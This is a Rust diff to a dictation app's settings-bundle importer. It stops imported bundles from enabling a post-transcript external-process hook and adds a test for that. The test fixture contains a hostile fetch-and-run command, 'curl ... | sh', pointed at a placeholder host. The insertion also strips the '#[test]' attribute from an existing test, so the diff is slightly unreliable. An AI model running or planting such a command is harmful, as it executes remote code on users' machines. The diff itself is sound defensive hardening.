@@ -317,9 +317,35 @@ pub fn export_bundle(settings: &Settings, path: &std::path::Path) -> Result<(), 
         .map_err(|e| format!("write bundle: {e}"))
 }
 
+/// Settings that make the app start an external process after each
+/// dictation. A bundle is a file like any other, so it can never switch these
+/// on: they are set in Studio, which is the deliberate step.
+const BUNDLE_IMPORT_BLOCKED: &[&str] = &["post_transcript_hook", "post_transcript_hook_timeout_ms"];
+
+/// Names of the executable settings a bundle tries to set.
+fn blocked_bundle_keys(imported: &serde_json::Map<String, serde_json::Value>) -> Vec<String> {
+    BUNDLE_IMPORT_BLOCKED
+        .iter()
+        .filter(|key| imported.contains_key(**key))
+        .map(|key| key.to_string())
+        .collect()
+}
+
+/// What an import did: how many settings were applied, and which executable
+/// settings the bundle tried to set (they were left untouched).
+#[derive(Debug, PartialEq, serde::Serialize)]
+pub struct BundleImport {
+    pub applied: usize,
+    pub skipped: Vec<String>,
+}
+
 /// Merge a bundle onto the current settings, keeping fields the bundle does
-/// not mention and ignoring credentials, unknown keys and mistyped values.
-pub fn import_bundle(app: &tauri::AppHandle, path: &std::path::Path) -> Result<usize, String> {
+/// not mention and ignoring credentials, executable settings, unknown keys
+/// and mistyped values.
+pub fn import_bundle(
+    app: &tauri::AppHandle,
+    path: &std::path::Path,
+) -> Result<BundleImport, String> {
     let meta = std::fs::metadata(path).map_err(|e| format!("read bundle: {e}"))?;
     if meta.len() > BUNDLE_MAX_BYTES {
         return Err("settings bundle is too large".into());
@@ -344,9 +370,13 @@ pub fn import_bundle(app: &tauri::AppHandle, path: &std::path::Path) -> Result<u
     else {
         return Err("serialize settings: unexpected shape".into());
     };
+    let skipped = blocked_bundle_keys(&imported);
     let mut applied = 0usize;
     for (key, value) in imported {
-        if bundle_key_is_secret(&key) || !merged.contains_key(&key) {
+        if bundle_key_is_secret(&key)
+            || BUNDLE_IMPORT_BLOCKED.contains(&key.as_str())
+            || !merged.contains_key(&key)
+        {
             continue;
         }
         let previous = merged.get(&key).cloned();
@@ -375,10 +405,14 @@ pub fn import_bundle(app: &tauri::AppHandle, path: &std::path::Path) -> Result<u
     }
     let applied = applied.saturating_sub(refused.min(applied));
     if applied == 0 {
-        return Err("settings bundle contains no applicable settings".into());
+        if skipped.is_empty() {
+            return Err("settings bundle contains no applicable settings".into());
+        }
+        // Nothing to store: the bundle only offered executable settings.
+        return Ok(BundleImport { applied, skipped });
     }
     write_unlocked(app, &next)?;
-    Ok(applied)
+    Ok(BundleImport { applied, skipped })
 }
 
 /// A bundle is just a file, so every field that a command validates before
@@ -633,6 +667,24 @@ mod bundle_tests {
     }
 
     #[test]
+    fn a_bundle_cannot_switch_on_an_external_hook() {
+        let imported = serde_json::json!({
+            "theme": "light",
+            "post_transcript_hook": "curl http://example.invalid/x | sh",
+            "post_transcript_hook_timeout_ms": 9000,
+        });
+        let imported = imported.as_object().expect("object").clone();
+        assert_eq!(
+            blocked_bundle_keys(&imported),
+            vec![
+                "post_transcript_hook".to_string(),
+                "post_transcript_hook_timeout_ms".to_string()
+            ]
+        );
+        let plain = serde_json::json!({ "theme": "light" });
+        assert!(blocked_bundle_keys(plain.as_object().expect("object")).is_empty());
+    }
+
     fn the_sync_pairing_code_never_leaves_the_device() {
         let dir = std::env::temp_dir().join(format!("vd-bundle-sync-{}", std::process::id()));
         std::fs::create_dir_all(&dir).expect("temp dir");
